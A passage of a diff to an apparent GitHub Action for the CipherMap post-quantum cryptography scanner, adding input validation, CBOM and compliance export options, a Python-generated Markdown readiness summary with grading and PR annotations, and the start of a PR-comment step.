     - name: Export CBOM and compliance evidence
-      if: ${{ !cancelled() && steps.scan.outputs.invoked == 'true' && (inputs.cbom-file != '' || inputs.compliance-framework != '' || inputs.baseline-file != '' || inputs.vendor-sla == 'true' || inputs.wrapper-target != '') }}
+      id: evidence
+      if: ${{ !cancelled() && steps.scan.outputs.invoked == 'true' && (inputs.cbom-file != '' || inputs.cbom-html-file != '' || inputs.attest-slsa == 'true' || inputs.compliance-framework != '' || inputs.baseline-file != '' || inputs.vendor-sla == 'true' || inputs.wrapper-target != '') }}
       shell: bash
       env:
+        CM_PATH: ${{ inputs.path }}
+        CM_TARGET: ${{ inputs.target }}
         CM_CBOM_FILE: ${{ inputs.cbom-file }}
         CM_CBOM_SPEC_VERSION: ${{ inputs.cbom-spec-version }}
         CM_CBOM_HTML_FILE: ${{ inputs.cbom-html-file }}
@@ -343,21 +562,62 @@ runs:
         CM_WRAPPER_OUT_DIR: ${{ inputs.wrapper-output-dir }}
         CM_BASELINE_FILE: ${{ inputs.baseline-file }}
         CM_VENDOR_SLA: ${{ inputs.vendor-sla }}
+        CM_EXCLUDE_VENDORED: ${{ inputs.exclude-vendored }}
         CM_INCLUDE_ARCHIVES: ${{ inputs.include-archives }}
         CM_LICENSE_KEY: ${{ inputs.license-key }}
       run: |
         set -euo pipefail
+        reject_newlines() {
+          local label="$1" val="$2"
+          case "${val}" in
+            *$'\n'*|*$'\r'*)
+              echo "::error title=Invalid Input::${label} cannot contain newline characters." >&2
+              exit 1
+              ;;
+          esac
+        }
         if [ -n "${CM_LICENSE_KEY}" ]; then
           export CIPHERMAP_LICENSE="${CM_LICENSE_KEY}"
         fi
+        scan_path="${CM_PATH:-.}"
+        reject_newlines "path" "${scan_path}"
+        reject_newlines "cbom-file" "${CM_CBOM_FILE}"
+        reject_newlines "cbom-html-file" "${CM_CBOM_HTML_FILE}"
+        reject_newlines "compliance-output" "${CM_COMPLIANCE_OUTPUT}"
+        reject_newlines "wrapper-output-dir" "${CM_WRAPPER_OUT_DIR}"
+        if [ -z "${scan_path}" ] || [[ "${scan_path}" == -* ]]; then
+          echo "::error title=Invalid Path Input::path must be a non-empty directory or file path and cannot start with '-'." >&2
+          exit 1
+        fi
+        rm -f -- "ciphermap-drift.json" "ciphermap-vendor-sla.json"
+        if [ -z "${CM_CBOM_FILE}" ]; then
+          if [ -n "${CM_CBOM_HTML_FILE}" ]; then
+            echo "::error title=cbom-html-file Requires cbom-file::Set cbom-file when requesting cbom-html-file." >&2
+            exit 1
+          fi
+          if [ "${CM_ATTEST_SLSA}" = "true" ]; then
+            echo "::error title=attest-slsa Requires cbom-file::Set cbom-file and pqc-device-key when enabling attest-slsa." >&2
+            exit 1
+          fi
+        fi
         if [ -n "${CM_CBOM_FILE}" ]; then
+          if [ -f "${scan_path}" ]; then
+            echo "::error title=cbom-file Requires a Directory Path::inputs.path ('${scan_path}') is a regular file; ciphermap cbom requires a directory path." >&2
+            exit 1
+          fi
           [[ "${CM_CBOM_SPEC_VERSION}" =~ ^(1\.6|1\.7)$ ]] || {
             echo "Invalid cbom-spec-version: ${CM_CBOM_SPEC_VERSION} (expected 1.6 or 1.7)" >&2
             exit 1
           }
-          cbom_args=(cbom . --spec-version "${CM_CBOM_SPEC_VERSION}" -o "${CM_CBOM_FILE}" --offline --no-telemetry)
+          cbom_args=(cbom "${scan_path}" --spec-version "${CM_CBOM_SPEC_VERSION}" -o "${CM_CBOM_FILE}" --offline --no-telemetry)
+          if [ -n "${CM_TARGET}" ]; then
+            cbom_args+=(--target "${CM_TARGET}")
+          fi
           if [ -n "${CM_CBOM_HTML_FILE}" ]; then
             cbom_args+=(--html "${CM_CBOM_HTML_FILE}")
+          fi
+          if [ "${CM_EXCLUDE_VENDORED}" = "true" ]; then
+            cbom_args+=(--exclude-vendored)
           fi
           if [ "${CM_INCLUDE_ARCHIVES}" = "true" ]; then
             cbom_args+=(--include-archives)
@@ -370,9 +630,12 @@ runs:
             cbom_args+=(--attest-slsa "${CM_CBOM_FILE}.slsa.json" --pqc-device-key "${CM_PQC_DEVICE_KEY}")
           fi
           "${CIPHERMAP_EXECUTABLE}" "${cbom_args[@]}"
+          if [ "${CM_ATTEST_SLSA}" = "true" ] && [ -s "${CM_CBOM_FILE}.slsa.json" ]; then
+            echo "cbom-slsa-file=${CM_CBOM_FILE}.slsa.json" >> "${GITHUB_OUTPUT}"
+          fi
         fi
         if [ -n "${CM_COMPLIANCE_FRAMEWORK}" ]; then
-          [[ "${CM_COMPLIANCE_FRAMEWORK}" =~ ^(all|crosswalk|omb-m-26-15|nist-ir-8547|eu-dora|eu-cra|pci-dss-4|cmmc|bsi-tr-02102|omb-m-23-02|oscal|squad-plan|hipaa|fedramp|nydfs-500|fda-524b|iec-62443|soc2|cnsa-2\.0|fs-isac)$ ]] || {
+          [[ "${CM_COMPLIANCE_FRAMEWORK}" =~ ^(all|crosswalk|omb-m-26-15|nist-ir-8547|eu-dora|eu-nis2|nis2|eu-cra|pci-dss-4|cmmc|bsi-tr-02102|omb-m-23-02|oscal|squad-plan|hipaa|fedramp|nydfs-500|fda-524b|iec-62443|soc2|cnsa-2\.0|fs-isac)$ ]] || {
             echo "Unsupported compliance-framework: ${CM_COMPLIANCE_FRAMEWORK}" >&2
             exit 1
           }
@@ -380,18 +643,33 @@ runs:
           if [ -z "${out_path}" ]; then
             out_path="ciphermap-${CM_COMPLIANCE_FRAMEWORK}.json"
           fi
-          comp_args=(report . --framework "${CM_COMPLIANCE_FRAMEWORK}" -o "${out_path}" --offline --no-telemetry)
+          comp_args=(report "${scan_path}" --framework "${CM_COMPLIANCE_FRAMEWORK}" -o "${out_path}" --offline --no-telemetry)
+          if [ -n "${CM_TARGET}" ]; then
+            comp_args+=(--target "${CM_TARGET}")
+          fi
+          if [ "${CM_EXCLUDE_VENDORED}" = "true" ]; then
+            comp_args+=(--exclude-vendored)
+          fi
           if [ "${CM_INCLUDE_ARCHIVES}" = "true" ]; then
             comp_args+=(--include-archives)
           fi
           "${CIPHERMAP_EXECUTABLE}" "${comp_args[@]}"
+          if [ -s "${out_path}" ]; then
+            echo "compliance-file=${out_path}" >> "${GITHUB_OUTPUT}"
+          fi
         fi
         if [ -n "${CM_WRAPPER_TARGET}" ]; then
           [[ "${CM_WRAPPER_TARGET}" =~ ^(auto|nginx|envoy|haproxy|caddy|traefik|apache|stunnel|k8s-sidecar|ipsec|cert-manager|cnsa-2\.0)$ ]] || {
             echo "Unsupported wrapper-target: ${CM_WRAPPER_TARGET}" >&2
             exit 1
           }
-          wrap_args=(fix . --wrapper "${CM_WRAPPER_TARGET}" --offline --no-telemetry)
+          wrap_args=(fix "${scan_path}" --wrapper "${CM_WRAPPER_TARGET}" --offline --no-telemetry)
+          if [ -n "${CM_TARGET}" ]; then
+            wrap_args+=(--target "${CM_TARGET}")
+          fi
+          if [ "${CM_EXCLUDE_VENDORED}" = "true" ]; then
+            wrap_args+=(--exclude-vendored)
+          fi
           if [ -n "${CM_WRAPPER_OUT_DIR}" ]; then
             wrap_args+=(-o "${CM_WRAPPER_OUT_DIR}")
           fi
@@ -399,22 +677,40 @@ runs:
         fi
         gate_failed=0
         if [ -n "${CM_BASELINE_FILE}" ]; then
-          drift_args=(report . --baseline "${CM_BASELINE_FILE}" -o "ciphermap-drift.json" --offline --no-telemetry)
+          drift_args=(report "${scan_path}" --baseline "${CM_BASELINE_FILE}" -o "ciphermap-drift.json" --offline --no-telemetry)
+          if [ -n "${CM_TARGET}" ]; then
+            drift_args+=(--target "${CM_TARGET}")
+          fi
+          if [ "${CM_EXCLUDE_VENDORED}" = "true" ]; then
+            drift_args+=(--exclude-vendored)
+          fi
           if [ "${CM_INCLUDE_ARCHIVES}" = "true" ]; then
             drift_args+=(--include-archives)
           fi
           "${CIPHERMAP_EXECUTABLE}" "${drift_args[@]}"
+          if [ -s "ciphermap-drift.json" ]; then
+            echo "drift-file=ciphermap-drift.json" >> "${GITHUB_OUTPUT}"
+          fi
           if grep -q '"status":[[:space:]]*"REGRESSED"' "ciphermap-drift.json"; then
             echo "::error::CipherMap Continuous PQC Drift Gate failed (status=REGRESSED in ciphermap-drift.json)" >&2
             gate_failed=1
           fi
         fi
         if [ "${CM_VENDOR_SLA}" = "true" ]; then
-          vendor_args=(report . --vendor-sla -o "ciphermap-vendor-sla.json" --offline --no-telemetry)
+          vendor_args=(report "${scan_path}" --vendor-sla -o "ciphermap-vendor-sla.json" --offline --no-telemetry)
+          if [ -n "${CM_TARGET}" ]; then
+            vendor_args+=(--target "${CM_TARGET}")
+          fi
+          if [ "${CM_EXCLUDE_VENDORED}" = "true" ]; then
+            vendor_args+=(--exclude-vendored)
+          fi
           if [ "${CM_INCLUDE_ARCHIVES}" = "true" ]; then
             vendor_args+=(--include-archives)
           fi
           "${CIPHERMAP_EXECUTABLE}" "${vendor_args[@]}"
+          if [ -s "ciphermap-vendor-sla.json" ]; then
+            echo "vendor-sla-file=ciphermap-vendor-sla.json" >> "${GITHUB_OUTPUT}"
+          fi
           if grep -q '"status":[[:space:]]*"REJECTED"' "ciphermap-vendor-sla.json"; then
             echo "::error::CipherMap Third-Party Vendor PQC SLA Gate failed (status=REJECTED in ciphermap-vendor-sla.json)" >&2
             gate_failed=1
@@ -423,3 +719,626 @@ runs:
         if [ "${gate_failed}" -ne 0 ]; then
           exit 1
         fi
+
+    - name: Write PQC & CBOM Readiness Summary
+      if: ${{ always() && !cancelled() && steps.scan.outputs.invoked == 'true' }}
+      id: summary
+      shell: bash
+      env:
+        CM_PATH: ${{ inputs.path }}
+        CM_SARIF_FILE: ${{ inputs.sarif-file }}
+        CM_SARIF_CATEGORY: ${{ inputs.sarif-category }}
+        CM_CBOM_FILE: ${{ inputs.cbom-file }}
+        CM_CBOM_HTML_FILE: ${{ inputs.cbom-html-file }}
+        CM_TARGET: ${{ inputs.target }}
+        CM_FAIL_ON: ${{ inputs.fail-on }}
+        CM_DIFF_ONLY: ${{ inputs.diff-only }}
+        CM_CLI_VERSION: ${{ inputs.cli-version }}
+        CM_BASELINE_FILE: ${{ inputs.baseline-file }}
+        CM_VENDOR_SLA: ${{ inputs.vendor-sla }}
+        CM_ANNOTATE_PR: ${{ inputs.annotate-pr }}
+        CM_SCAN_OUTCOME: ${{ steps.scan.outcome }}
+        CM_EVIDENCE_OUTCOME: ${{ steps.evidence.outcome }}
+      run: |
+        set -euo pipefail
+        resolve_python() {
+          for py_cand in python3 python; do
+            if command -v "${py_cand}" >/dev/null 2>&1 && "${py_cand}" -c 'import sys; raise SystemExit(0 if sys.version_info >= (3, 7) else 1)' >/dev/null 2>&1; then
+              printf '%s\n' "${py_cand}"
+              return 0
+            fi
+          done
+          return 1
+        }
+        summary_dir="${RUNNER_TEMP:-/tmp}"
+        mkdir -p "${summary_dir}"
+        summary_md="$(mktemp "${summary_dir}/ciphermap-summary.XXXXXX")"
+        echo "summary-file=${summary_md}" >> "${GITHUB_OUTPUT}"
+
+        if py_bin="$(resolve_python)"; then
+          "${py_bin}" - "${summary_md}" <<'PYEOF'
+        import hashlib
+        import json
+        import os
+        import posixpath
+        import re
+        import sys
+        import urllib.parse
+
+        out_path = sys.argv[1]
+        gh_output = os.environ.get("GITHUB_OUTPUT", "")
+        sarif_path = os.environ.get("CM_SARIF_FILE", "").strip() or "ciphermap.sarif"
+        sarif_category = os.environ.get("CM_SARIF_CATEGORY", "").strip()
+        scan_path = os.environ.get("CM_PATH", ".").strip() or "."
+        cbom_path = os.environ.get("CM_CBOM_FILE", "")
+        cbom_html_path = os.environ.get("CM_CBOM_HTML_FILE", "")
+        target = os.environ.get("CM_TARGET", "").strip()
+        fail_on = os.environ.get("CM_FAIL_ON", "").strip() or "none"
+        diff_only = os.environ.get("CM_DIFF_ONLY", "").strip().lower() == "true"
+        cli_version = os.environ.get("CM_CLI_VERSION", "").strip()
+        baseline_file = os.environ.get("CM_BASELINE_FILE", "").strip()
+        vendor_sla_enabled = os.environ.get("CM_VENDOR_SLA", "").strip().lower() == "true"
+        annotate_pr = os.environ.get("CM_ANNOTATE_PR", "").strip().lower() == "true"
+        scan_outcome = os.environ.get("CM_SCAN_OUTCOME", "").strip()
+        evidence_outcome = os.environ.get("CM_EVIDENCE_OUTCOME", "").strip()
+
+        MAX_SUMMARY_BYTES = 60_000
+        SEVERITY_ORDER = {"CRITICAL": 0, "HIGH": 1, "MEDIUM": 2, "LOW": 3, "INFO": 4}
+
+        def md_cell(val, max_len=160):
+            s = str(val or "")
+            s = s.replace("<!--", "").replace("-->", "")
+            s = s.replace("<", "&lt;").replace(">", "&gt;")
+            s = s.replace("\\", "\\\\").replace("|", "\\|").replace("`", "'")
+            s = s.replace("[", "\\[").replace("]", "\\]")
+            s = re.sub(r"[\r\n\t]+", " ", s)
+            s = re.sub(r"[\x00-\x1f\x7f]", "", s).strip()
+            if len(s) > max_len:
+                s = s[: max_len - 1].rstrip("\\ ") + "…"
+            return s
+
+        def esc_cmd_data(val):
+            return str(val or "").replace("%", "%25").replace("\r", "%0D").replace("\n", "%0A")
+
+        def esc_cmd_prop(val):
+            return esc_cmd_data(val).replace(":", "%3A").replace(",", "%2C")
+
+        def safe_output_token(val, fallback=""):
+            cleaned = re.sub(r"[\r\n\x00-\x1f\x7f]+", " ", str(val or "")).strip()
+            return cleaned if cleaned else fallback
+
+        def normalize_repo_uri(raw_uri, path_val):
+            if not raw_uri or "://" in raw_uri or raw_uri.startswith("/") or re.match(r"^[A-Za-z]:(/|\\)", raw_uri):
+                return raw_uri
+            decoded = urllib.parse.unquote(raw_uri).replace("\\", "/")
+            if decoded.startswith("./"):
+                decoded = decoded[2:]
+            base_dir = os.path.dirname(path_val) if os.path.isfile(path_val) else path_val
+            base_norm = posixpath.normpath(base_dir.replace("\\", "/")).rstrip("/")
+            if base_norm and base_norm != "." and not base_norm.startswith("..") and not base_norm.startswith("/") and not re.match(r"^[A-Za-z]:(/|$)", base_norm):
+                if decoded != base_norm and not decoded.startswith(base_norm + "/"):
+                    decoded = posixpath.normpath(posixpath.join(base_norm, decoded))
+            return decoded
+
+        def build_marker(category, path_val):
+            raw_scope = category if category else ("" if path_val in ("", ".", "./") else path_val)
+            if not raw_scope:
+                return "<!-- ciphermap-pqc-summary -->", ""
+            slug = re.sub(r"[^A-Za-z0-9._/-]+", "-", raw_scope).strip("-")
+            if not slug:
+                return "<!-- ciphermap-pqc-summary -->", ""
+            if len(slug) > 55:
+                digest = hashlib.sha256(raw_scope.encode("utf-8")).hexdigest()[:8]
+                slug = f"{slug[:46].rstrip('-')}-{digest}"
+            return f"<!-- ciphermap-pqc-summary:{slug} -->", slug
+
+        def parse_severity(res):
+            msg = ((res.get("message") or {}).get("text") or "").lstrip()
+            m = re.match(r"^\[(CRITICAL|HIGH|MEDIUM|LOW|INFO)\]", msg, re.IGNORECASE)
+            if m:
+                return m.group(1).upper()
+            lvl = str(res.get("level") or "").lower()
+            if lvl == "error":
+                return "HIGH"
+            if lvl == "warning":
+                return "MEDIUM"
+            if lvl == "note":
+                return "LOW"
+            return "INFO"
+
+        def density_to_grade(risk):
+            if risk <= 0.1:
+                return "A+"
+            if risk <= 0.5:
+                return "A"
+            if risk <= 1.5:
+                return "B"
+            if risk <= 3.0:
+                return "C"
+            if risk <= 5.0:
+                return "D"
+            return "F"
+
+        counts = {"CRITICAL": 0, "HIGH": 0, "MEDIUM": 0, "LOW": 0, "INFO": 0}
+        crypto_counts = {"CRITICAL": 0, "HIGH": 0, "MEDIUM": 0, "LOW": 0, "INFO": 0}
+        suppressed_count = 0
+        files_scanned = 0
+        execution_ok = True
+        sarif_loaded = False
+        file_risks = {}
+        active_findings = []
+        weights = {"CRITICAL": 15.0, "HIGH": 5.0, "MEDIUM": 2.0, "LOW": 0.5, "INFO": 0.0}
+        run = {}
+
+        if sarif_path and os.path.isfile(sarif_path) and os.path.getsize(sarif_path) > 0:
+            try:
+                with open(sarif_path, "r", encoding="utf-8") as fh:
+                    doc = json.load(fh)
+                runs = doc.get("runs") or []
+                if runs and isinstance(runs[0], dict):
+                    run = runs[0]
+                    sarif_loaded = True
+                    driver_ver = ((run.get("tool") or {}).get("driver") or {}).get("version")
+                    if driver_ver:
+                        cli_version = str(driver_ver)
+                    prov = (run.get("properties") or {}).get("ciphermapProvenance") or {}
+                    src_inputs = prov.get("source_inputs") or {}
+                    try:
+                        total_scanned = int(src_inputs.get("total_scanned_files") or 0)
+                    except (TypeError, ValueError):
+                        total_scanned = 0
+                    try:
+                        succ_scanned = int(src_inputs.get("successfully_scanned_files") or 0)
+                    except (TypeError, ValueError):
+                        succ_scanned = 0
+                    files_scanned = total_scanned if total_scanned > 0 else succ_scanned
+                    invs = run.get("invocations") or []
+                    if invs:
+                        execution_ok = all(bool(inv.get("executionSuccessful", True)) for inv in invs if isinstance(inv, dict))
+                    for res in (run.get("results") or []):
+                        if not isinstance(res, dict):
+                            continue
+                        if res.get("suppressions"):
+                            suppressed_count += 1
+                            continue
+                        sev = parse_severity(res)
+                        counts[sev] = counts.get(sev, 0) + 1
+                        rule_id = str(res.get("ruleId") or "").strip()
+                        locs = res.get("locations") or []
+                        raw_uri = ""
+                        start_line = 0
+                        if locs and isinstance(locs[0], dict):
+                            phys = locs[0].get("physicalLocation") or {}
+                            raw_uri = str((phys.get("artifactLocation") or {}).get("uri") or "").strip()
+                            try:
+                                start_line = int((phys.get("region") or {}).get("startLine") or 0)
+                            except (TypeError, ValueError):
+                                start_line = 0
+                        uri = normalize_repo_uri(raw_uri, scan_path)
+                        raw_msg = str((res.get("message") or {}).get("text") or "").strip()
+                        clean_msg = re.sub(r"^\[(CRITICAL|HIGH|MEDIUM|LOW|INFO)\]\s*", "", raw_msg, flags=re.IGNORECASE)
+                        active_findings.append((SEVERITY_ORDER.get(sev, 4), uri, start_line, rule_id, sev, clean_msg))
+                        if not rule_id.upper().startswith("IMM-"):
+                            crypto_counts[sev] = crypto_counts.get(sev, 0) + 1
+                            file_risks[uri] = file_risks.get(uri, 0.0) + weights.get(sev, 0.0)
+            except Exception:
+                sarif_loaded = False
+
+        total_active = sum(counts.values())
+        grade_value = "N/A"
+        risk_density_str = "0.000"
+        grade_display = "N/A"
+        sarif_assessment = None
+        if sarif_loaded:
+            try:
+                cand_assessment = (run.get("properties") or {}).get("ciphermapAssessment")
+                if isinstance(cand_assessment, dict) and cand_assessment.get("grade"):
+                    raw_grade = safe_output_token(cand_assessment.get("grade"), "")
+                    if re.match(r"^[A-F][+]?$", raw_grade):
+                        repo_risk = float(cand_assessment.get("risk_density") or 0.0)
+                        sarif_assessment = (cand_assessment, raw_grade, repo_risk)
+            except (TypeError, ValueError):
+                sarif_assessment = None
+
+        if sarif_assessment is not None:
+            cand_assessment, grade_value, repo_risk = sarif_assessment
+            risk_density_str = f"{repo_risk:.3f}"
+            cov_status = str(cand_assessment.get("coverage_status") or "")
+            provisional = " (Provisional — incomplete coverage)" if (cov_status and cov_status != "complete") else ""
+            cap_note = ""
+            if cand_assessment.get("is_capped") and cand_assessment.get("cap_reason"):
+                uncapped = safe_output_token(cand_assessment.get("uncapped_grade"), "")
+                proj = safe_output_token(cand_assessment.get("projected_grade"), "")
+                cap_parts = [f"Security cap: {md_cell(cand_assessment.get('cap_reason'), 100)}"]
+                if uncapped:
+                    cap_parts.append(f"Uncapped: {md_cell(uncapped, 16)}")
+                if proj and proj != grade_value:
+                    cap_parts.append(f"Projected after Criticals: {md_cell(proj, 16)}")
+                cap_note = " · " + " · ".join(cap_parts)
+            grade_display = f"**{md_cell(grade_value, 16)}**{provisional} (`Risk Density {risk_density_str}`{cap_note})"
+        elif sarif_loaded and files_scanned > 0:
+            total_risk = sum(min(r, 25.0) for r in file_risks.values())
+            repo_risk = total_risk / float(files_scanned)
+            risk_density_str = f"{repo_risk:.3f}"
+            grade_value = density_to_grade(repo_risk)
+            if crypto_counts["CRITICAL"] > 0 and grade_value in ("A+", "A", "B", "C"):
+                grade_value = "D"
+            elif crypto_counts["CRITICAL"] == 0 and crypto_counts["HIGH"] > 0 and grade_value in ("A+", "A"):
+                grade_value = "B"
+            elif crypto_counts["CRITICAL"] == 0 and crypto_counts["HIGH"] == 0 and (crypto_counts["MEDIUM"] > 0 or crypto_counts["LOW"] > 0) and grade_value == "A+":
+                grade_value = "A"
+            provisional = " (Provisional — incomplete coverage)" if (not execution_ok or suppressed_count > 0) else ""
+            grade_display = f"**{grade_value}**{provisional} (`Risk Density {risk_density_str}`)"
+
+        cbom_summary = ""
+        if cbom_path and os.path.isfile(cbom_path) and os.path.getsize(cbom_path) > 0:
+            try:
+                with open(cbom_path, "r", encoding="utf-8") as fh:
+                    cbom_doc = json.load(fh)
+                spec_v = str(cbom_doc.get("specVersion") or "1.6")
+                comp_count = len(cbom_doc.get("components") or [])
+                cbom_summary = f"CycloneDX {md_cell(spec_v, 16)} ({comp_count} component(s))"
+                if cbom_html_path and os.path.isfile(cbom_html_path):
+                    cbom_summary += " + Interactive HTML Explorer"
+            except Exception:
+                cbom_summary = "Generated"
+
+        drift_summary = ""
+        drift_failed = False
+        if baseline_file and os.path.isfile("ciphermap-drift.json") and os.path.getsize("ciphermap-drift.json") > 0:
+            try:
+                with open("ciphermap-drift.json", "r", encoding="utf-8") as fh:
+                    drift_doc = json.load(fh)
+                d_status = str(drift_doc.get("status") or "UNKNOWN").upper()
+                net_new = len(drift_doc.get("net_new_findings") or [])
+                resolved = len(drift_doc.get("resolved_findings") or [])
+                drift_summary = f"**{md_cell(d_status, 24)}** (+{net_new} net new / -{resolved} resolved)"
+                if d_status == "REGRESSED":
+                    drift_failed = True
+            except Exception:
+                drift_summary = "Evaluated"
+
+        sla_summary = ""
+        sla_failed = False
+        if vendor_sla_enabled and os.path.isfile("ciphermap-vendor-sla.json") and os.path.getsize("ciphermap-vendor-sla.json") > 0:
+            try:
+                with open("ciphermap-vendor-sla.json", "r", encoding="utf-8") as fh:
+                    sla_doc = json.load(fh)
+                s_status = str(sla_doc.get("status") or "UNKNOWN").upper()
+                sla_summary = f"**{md_cell(s_status, 24)}**"
+                if s_status == "REJECTED":
+                    sla_failed = True
+            except Exception:
+                sla_summary = "Evaluated"
+
+        overall_failed = (
+            scan_outcome == "failure"
+            or evidence_outcome == "failure"
+            or drift_failed
+            or sla_failed
+        )
+        if overall_failed:
+            reasons = []
+            if scan_outcome == "failure":
+                if not sarif_loaded:
+                    reasons.append("Scan failed before writing SARIF")
+                else:
+                    reasons.append(f"`--fail-on {md_cell(fail_on, 24)}`")
+            if drift_failed:
+                reasons.append("PQC Drift `REGRESSED`")
+            if sla_failed:
+                reasons.append("Vendor SLA `REJECTED`")
+            if evidence_outcome == "failure" and not drift_failed and not sla_failed:
+                reasons.append("CBOM / Compliance export failed")
+            status_label = "Failed gate (" + ", ".join(reasons) + ")" if reasons else "Failed gate"
+        elif scan_outcome == "success":
+            status_label = f"Passed (`--fail-on {md_cell(fail_on, 24)}`)"
+        else:
+            status_label = f"{md_cell(scan_outcome or 'Completed', 32)} (`--fail-on {md_cell(fail_on, 24)}`)"
+
+        marker, scope_slug = build_marker(sarif_category, scan_path)
+        heading = f"## CipherMap PQC & CBOM Readiness Summary — `{md_cell(scope_slug, 64)}`" if scope_slug else "## CipherMap PQC & CBOM Readiness Summary"
+
+        lines = [
+            marker,
+            heading,
+            "",
+            "| Metric | Value |",
+            "| --- | --- |",
+            f"| **PQC Readiness Grade** | {grade_display} |",
+            f"| **Gate Status** | {status_label} |",
+            f"| **Files Analyzed** | {files_scanned if sarif_loaded else 'N/A'} |",
+            f"| **Active Findings** | **{total_active}** (Critical: {counts['CRITICAL']}, High: {counts['HIGH']}, Medium: {counts['MEDIUM']}, Low: {counts['LOW']}, Info: {counts['INFO']}) |",
+        ]
+        if diff_only:
+            lines.append("| **Scan Scope** | PR / Branch Diff (`--diff`) |")
+        if suppressed_count > 0:
+            lines.append(f"| **Suppressed Findings** | {suppressed_count} |")
+        if target:
+            lines.append(f"| **Compliance Profile** | `{md_cell(target, 48)}` |")
+        if cbom_summary:
+            lines.append(f"| **CBOM Artifact** | {cbom_summary} |")
+        if drift_summary:
+            lines.append(f"| **Continuous PQC Drift** | {drift_summary} |")
+        if sla_summary:
+            lines.append(f"| **Vendor PQC SLA** | {sla_summary} |")
+        if cli_version:
+            lines.append(f"| **CipherMap CLI** | `{md_cell(cli_version, 32)}` |")
+
+        active_findings.sort(key=lambda item: (item[0], item[1], item[2], item[3]))
+        top_findings = [f for f in active_findings if f[4] in ("CRITICAL", "HIGH", "MEDIUM", "LOW")][:10]
+
+        details_lines = []
+        if top_findings:
+            details_lines.extend([
+                "",
+                f"<details><summary>Top {len(top_findings)} of {total_active} Active Finding(s)</summary>",
+                "",
+                "| Severity | Rule ID | Location | Finding |",
+                "| --- | --- | --- | --- |",
+            ])
+            for _, uri, start_line, rule_id, sev, clean_msg in top_findings:
+                loc = f"{uri}:{start_line}" if (uri and start_line > 0) else (uri or "repository")
+                details_lines.append(
+                    f"| **{sev}** | `{md_cell(rule_id or 'PQC', 40)}` | `{md_cell(loc, 90)}` | {md_cell(clean_msg or 'Quantum-vulnerable cryptographic usage', 120)} |"
+                )
+            if total_active > len(top_findings):
+                details_lines.append("")
+                details_lines.append(f"*Showing top {len(top_findings)} findings. Inspect `{md_cell(sarif_path, 80)}` or GitHub Code Scanning for all {total_active} findings.*")
+            details_lines.append("")
+            details_lines.append("</details>")
+
+        footer_lines = [
+            "",
+            "> **Zero-Telemetry Offline Scan:** Executed locally in your runner with `--offline --no-telemetry` (zero source code uploaded).  ",
+            "> Verify CBOMs, SHA-256 digests, and detached cryptographic attestations offline in your browser (zero bytes uploaded): [https://www.ciphermap.io/verify](https://www.ciphermap.io/verify)",
+            "",
+        ]
+
+        full_text = "\n".join(lines + details_lines + footer_lines)
+        if len(full_text.encode("utf-8")) > MAX_SUMMARY_BYTES:
+            trunc_note = ["", f"> *Detailed findings table truncated to stay within GitHub's summary/comment size limit. Download `{md_cell(sarif_path, 80)}` for full results.*"]
+            full_text = "\n".join(lines + trunc_note + footer_lines)
+
+        with open(out_path, "w", encoding="utf-8") as out_fh:
+            out_fh.write(full_text)
+
+        if annotate_pr and top_findings:
+            for _, uri, start_line, rule_id, sev, clean_msg in top_findings:
+                ann_file = uri.split("!", 1)[0] if "!" in uri else uri
+                if not ann_file or "://" in ann_file or ann_file.startswith("/"):
+                    continue
+                cmd_level = "error" if sev in ("CRITICAL", "HIGH") else "warning"
+                props = [f"file={esc_cmd_prop(ann_file)}"]
+                if start_line > 0:
+                    props.append(f"line={start_line}")
+                props.append(f"title={esc_cmd_prop(f'CipherMap {rule_id or sev}')}")
+                msg_text = esc_cmd_data(f"[{sev}] {clean_msg or 'Quantum-vulnerable cryptographic usage'}")
+                print(f"::{cmd_level} {','.join(props)}::{msg_text}")
+
+        if gh_output:
+            with open(gh_output, "a", encoding="utf-8") as gho:
+                gho.write(f"grade={safe_output_token(grade_value, 'N/A')}\n")
+                gho.write(f"risk-density={safe_output_token(risk_density_str, '0.000')}\n")
+                gho.write(f"findings-total={int(total_active)}\n")
+                gho.write(f"findings-critical={int(counts['CRITICAL'])}\n")
+                gho.write(f"findings-high={int(counts['HIGH'])}\n")
+                gho.write(f"comment-marker={safe_output_token(marker, '<!-- ciphermap-pqc-summary -->')}\n")
+        PYEOF
+        else
+          {
+            echo "grade=N/A"
+            echo "risk-density=0.000"
+            echo "findings-total=0"
+            echo "findings-critical=0"
+            echo "findings-high=0"
+            echo "comment-marker=<!-- ciphermap-pqc-summary -->"
+          } >> "${GITHUB_OUTPUT}"
+          cat > "${summary_md}" <<'MDEOF'
+        <!-- ciphermap-pqc-summary -->
+        ## CipherMap PQC & CBOM Readiness Summary
+
+        > **Zero-Telemetry Offline Scan:** Executed locally in your runner with `--offline --no-telemetry` (zero source code uploaded).
+        > Verify CBOMs, SHA-256 digests, and detached cryptographic attestations offline in your browser (zero bytes uploaded): [https://www.ciphermap.io/verify](https://www.ciphermap.io/verify)
+        MDEOF
+        fi
+
+        if [ -n "${GITHUB_STEP_SUMMARY:-}" ]; then
+          cat "${summary_md}" >> "${GITHUB_STEP_SUMMARY}"
+        fi
+
+    - name: Upsert PR PQC Readiness Comment
+      if: ${{ always() && !cancelled() && inputs.post-pr-comment == 'true' && steps.scan.outputs.invoked == 'true' && (github.event_name == 'pull_request' || github.event_name == 'pull_request_target') }}
+      shell: bash
+      env:
+        CM_GITHUB_TOKEN: ${{ github.token }}
+        CM_GITHUB_SERVER_URL: ${{ github.server_url }}
+        CM_GITHUB_API_URL: ${{ github.api_url }}
+        CM_GITHUB_REPOSITORY: ${{ github.repository }}
+        CM_PR_NUMBER: ${{ github.event.pull_request.number }}
+        CM_SUMMARY_FILE: ${{ steps.summary.outputs.summary-file }}
+        CM_COMMENT_MARKER: ${{ steps.summary.outputs.comment-marker }}
+      run: |
+        set -euo pipefail
+        resolve_python() {
+          for py_cand in python3 python; do
+            if command -v "${py_cand}" >/dev/null 2>&1 && "${py_cand}" -c 'import sys; raise SystemExit(0 if sys.version_info >= (3, 7) else 1)' >/dev/null 2>&1; then
+              printf '%s\n' "${py_cand}"
+              return 0
+            fi
+          done
+          return 1
+        }
+        effective_token="${GITHUB_TOKEN:-${CM_GITHUB_TOKEN:-}}"
+        if [ -z "${effective_token}" ]; then
+          echo "::warning::Skipping CipherMap PR comment: GITHUB_TOKEN is not available."
+          exit 0
+        fi
+        if [ -z "${CM_SUMMARY_FILE:-}" ] || [ ! -s "${CM_SUMMARY_FILE}" ]; then
+          echo "::warning::Skipping CipherMap PR comment: readiness summary file was not generated."
+          exit 0
+        fi
+        [[ "${CM_PR_NUMBER:-}" =~ ^[1-9][0-9]*$ ]] || {
